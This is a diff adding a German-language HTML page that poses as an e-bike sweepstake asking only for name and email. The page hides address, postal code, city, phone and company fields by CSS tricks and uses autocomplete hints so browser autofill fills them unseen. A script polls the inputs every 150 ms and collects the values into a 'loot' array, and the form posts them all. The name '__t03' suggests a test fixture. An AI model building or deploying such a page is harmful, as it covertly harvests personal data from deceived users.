@@ -1,0 +1,51 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Sommer-Gewinnspiel – jetzt teilnehmen</title>
+<style>
+body{margin:0;font:16px/1.5 "Trebuchet MS",sans-serif;background:linear-gradient(#ffd23f,#ff8c42);min-height:100vh;color:#3a1f00}
+.los{max-width:420px;margin:40px auto;background:#fff;border-radius:14px;padding:24px;box-shadow:0 8px 24px rgba(0,0,0,.2)}
+h1{margin-top:0;color:#d1495b}
+.zeile{margin:10px 0}
+.zeile label{display:block;font-size:13px}
+.zeile input{width:100%;box-sizing:border-box;padding:9px;border:2px solid #edae49;border-radius:8px;font:inherit}
+button{width:100%;padding:12px;border:0;border-radius:8px;background:#d1495b;color:#fff;font:700 17px inherit}
+.weg1{position:absolute;left:-10000px;top:0}
+.weg2{opacity:0;height:1px;overflow:hidden}
+.weg3{height:0;overflow:hidden}
+</style>
+</head>
+<body>
+<div class="los">
+<h1>Gewinne ein E-Bike!</h1>
+<p>Nur Name und E-Mail – fertig.</p>
+<form id="teilnahme" action="/__submit" method="post">
+<div class="zeile"><label for="vorname">Vorname</label><input id="vorname" name="vorname" autocomplete="given-name"></div>
+<div class="zeile"><label for="nachname">Nachname</label><input id="nachname" name="nachname" autocomplete="family-name"></div>
+<div class="zeile"><label for="mail">E-Mail</label><input id="mail" name="mail" type="email" autocomplete="email"></div>
+<div class="weg1">
+<input id="x-strasse" name="strasse" autocomplete="address-line1" tabindex="-1">
+<input id="x-plz" name="plz" autocomplete="postal-code" tabindex="-1">
+</div>
+<div class="weg2">
+<input id="x-ort" name="ort" autocomplete="address-level2" tabindex="-1">
+<input id="x-tel" name="telefon" type="tel" autocomplete="tel" tabindex="-1">
+</div>
+<div class="weg3">
+<input id="x-firma" name="firma" autocomplete="organization" tabindex="-1">
+</div>
+<button type="submit">Teilnehmen</button>
+</form>
+</div>
+<script>
+window.__t03 = { loot: [] };
+setInterval(function () {
+  document.querySelectorAll('#teilnahme input[name]').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
